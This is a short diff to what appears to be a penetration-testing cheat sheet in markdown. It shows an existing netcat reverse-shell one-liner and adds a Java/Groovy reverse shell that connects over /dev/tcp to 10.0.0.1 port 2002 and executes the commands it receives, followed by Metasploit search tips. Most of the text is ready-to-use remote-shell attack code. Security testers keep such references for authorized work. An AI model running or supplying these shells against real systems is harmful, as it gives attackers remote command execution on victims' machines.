@@ -23,6 +23,12 @@ or
 ```
 rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.0.0.1 1234 >/tmp/f
 ```
+* Java
+```
+r = Runtime.getRuntime()
+p = r.exec(["/bin/bash","-c","exec 5<>/dev/tcp/10.0.0.1/2002;cat <&5 | while read line; do \$line 2>&5 >&5; done"] as String[])
+p.waitFor()
+```
 __Metasploit search tips__
 * "search help"
 * Can use keywords. Ex: "search type:exploits"
